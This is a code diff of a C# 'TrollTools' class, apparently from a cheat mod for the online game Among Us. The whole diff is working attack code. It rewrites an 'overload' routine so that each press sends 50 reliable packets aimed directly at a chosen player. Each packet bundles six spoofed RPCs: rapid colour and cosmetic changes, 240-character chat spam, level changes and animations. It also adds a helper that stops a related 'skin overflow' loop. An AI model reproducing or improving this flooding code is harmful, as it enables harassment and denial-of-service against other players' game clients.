@@ -185,7 +185,7 @@ internal static class TrollTools
         NetworkedPlayerInfo.PlayerOutfit outfit = me.CurrentOutfit;
         if (outfit == null)
         {
-            StopSkinOverflow();
+            StopOverflow();
             return;
         }
 
@@ -200,6 +200,13 @@ internal static class TrollTools
         }
 
         batch.FinishBatch();
+    }
+
+    private static void StopOverflow()
+    {
+        skinOverflow = false;
+        overflowEnds = 0f;
+        nextOverflowWave = 0f;
     }
 
     internal static void StartNullstorm()
@@ -533,92 +540,90 @@ internal static class TrollTools
     {
         CacheOverloadCosmetics();
 
-        // One press sends 50 Viper-style six-RPC bursts directly to this player.
+        // One press sends 50 Viper-style six-RPC packets directly to this player.
         for (int burst = 0; burst < LobbyBursts; burst++)
         {
-            for (int i = 0; i < LobbyRpcsPerBurst; i++)
+            MessageWriter writer = MessageWriter.Get(SendOption.Reliable);
+            try
             {
-                RpcKind kind = overloadPool[(overloadPoolOffset + i) % overloadPool.Length];
-                FireLobbyRpc(kind, target);
+                // GameDataTo -> selected player's OwnerId only.
+                writer.StartMessage((byte)InnerNet.Tags.GameDataTo);
+                writer.Write(AmongUsClient.Instance.GameId);
+                writer.WritePacked(target.OwnerId);
+
+                for (int i = 0; i < LobbyRpcsPerBurst; i++)
+                {
+                    RpcKind kind = overloadPool[(overloadPoolOffset + i) % overloadPool.Length];
+                    writer.StartMessage((byte)GameDataTypes.RpcFlag);
+                    writer.WritePacked(target.NetId);
+                    WriteLobbyRpc(kind, writer);
+                    writer.EndMessage();
+                }
+
+                writer.EndMessage();
+                AmongUsClient.Instance.SendOrDisconnect(writer);
+            }
+            finally
+            {
+                writer.Recycle();
             }
 
             overloadPoolOffset = (overloadPoolOffset + 1) % overloadPool.Length;
         }
     }
 
-    private static void FireLobbyRpc(RpcKind kind, PlayerControl target)
+    private static void WriteLobbyRpc(RpcKind kind, MessageWriter writer)
     {
         switch (kind)
         {
             case RpcKind.Color:
-                byte color = (byte)(++overloadSpin % Palette.PlayerColors.Length);
-                SendLobbyRaw(RpcCalls.SetColor, target, writer => writer.Write(color));
+                writer.Write((byte)RpcCalls.SetColor);
+                writer.Write((byte)(++overloadSpin % Palette.PlayerColors.Length));
                 break;
 
             case RpcKind.Hat:
-                SendLobbyString(RpcCalls.SetHatStr, target, PickOverloadCosmetic(overloadHats));
+                WriteLobbyCosmetic(writer, RpcCalls.SetHatStr, PickOverloadCosmetic(overloadHats));
                 break;
 
             case RpcKind.Skin:
-                SendLobbyString(RpcCalls.SetSkinStr, target, PickOverloadCosmetic(overloadSkins));
+                WriteLobbyCosmetic(writer, RpcCalls.SetSkinStr, PickOverloadCosmetic(overloadSkins));
                 break;
 
             case RpcKind.Visor:
-                SendLobbyString(RpcCalls.SetVisorStr, target, PickOverloadCosmetic(overloadVisors));
+                WriteLobbyCosmetic(writer, RpcCalls.SetVisorStr, PickOverloadCosmetic(overloadVisors));
                 break;
 
             case RpcKind.Pet:
-                SendLobbyString(RpcCalls.SetPetStr, target, PickOverloadCosmetic(overloadPets));
+                WriteLobbyCosmetic(writer, RpcCalls.SetPetStr, PickOverloadCosmetic(overloadPets));
                 break;
 
             case RpcKind.Chat:
-                string chat = new string('W', 240);
-                SendLobbyRaw(RpcCalls.SendChat, target, writer => writer.Write(chat));
+                writer.Write((byte)RpcCalls.SendChat);
+                writer.Write(new string('W', 240));
                 break;
 
             case RpcKind.Level:
-                uint level = (uint)(++overloadSpin * 7);
-                SendLobbyRaw(RpcCalls.SetLevel, target, writer => writer.Write(level));
+                writer.Write((byte)RpcCalls.SetLevel);
+                writer.Write((uint)(++overloadSpin * 7));
                 break;
 
             case RpcKind.Anim:
-                SendLobbyRaw(RpcCalls.PlayAnimation, target, writer => writer.Write((byte)0));
+                writer.Write((byte)RpcCalls.PlayAnimation);
+                writer.Write((byte)0);
                 break;
         }
+    }
+
+    private static void WriteLobbyCosmetic(MessageWriter writer, RpcCalls call, string productId)
+    {
+        writer.Write((byte)call);
+        writer.Write(productId);
     }
 
     private static string PickOverloadCosmetic(List<string> source)
     {
         if (source.Count == 0) return MissingCosmetic;
         return source[++overloadSpin % source.Count];
-    }
-
-    private static void SendLobbyString(RpcCalls call, PlayerControl target, string productId)
-    {
-        SendLobbyRaw(call, target, writer => writer.Write(productId));
-    }
-
-    private static void SendLobbyRaw(RpcCalls call, PlayerControl target, Action<MessageWriter> body)
-    {
-        AmongUsClient client = AmongUsClient.Instance;
-        if (client == null || target == null) return;
-
-        MessageWriter writer = MessageWriter.Get(SendOption.Reliable);
-        try
-        {
-            // Same raw sender supplied by ViperMenu's OverloadHandler.
-            writer.StartMessage((byte)MessageTag.RPC);
-            writer.WritePacked(target.NetId);
-            writer.Write((byte)call);
-            body(writer);
-            writer.EndMessage();
-
-            client.SendRPC((byte)call, writer, (uint)target.OwnerId, true);
-        }
-        finally
-        {
-            writer.Recycle();
-        }
     }
 
     private static void Remember(PlayerControl player, int gameId)
